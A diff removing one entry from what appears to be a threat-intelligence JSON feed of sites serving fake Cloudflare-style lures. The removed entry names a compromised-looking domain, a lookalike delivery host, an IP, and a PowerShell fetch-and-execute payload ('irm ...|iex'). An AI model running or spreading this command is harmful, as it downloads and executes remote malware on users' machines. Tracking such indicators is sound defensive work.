@@ -800,24 +800,5 @@
     ],
     "ReportId": "cmxhwwzjd01xp0oml2s9mpyro",
     "ScannedAt": "2026-12-10T18:50:38.776000+00:00"
-  },
-  {
-    "UrlDomain": "www.tkplusdental.co.uk",
-    "DeliveryUrl": [
-      "cloflare-codes.beer"
-    ],
-    "PayloadUrl": [
-      "https://cloflare-codes.beer/6871ee4db8c43f75"
-    ],
-    "IP": [
-      "46.30.215.155"
-    ],
-    "Related": [],
-    "Payload": "irm 'cloflare-codes.beer/6871ee4db8c43f75'|iex;",
-    "ResolvedDownloadUrl": [
-      "https://cloflare-codes.beer/6871ee4db8c43f75"
-    ],
-    "ReportId": "cmxht0wiy01te0omlnqfk3e0c",
-    "ScannedAt": "2026-12-10T17:01:43.022000+00:00"
   }
 ]
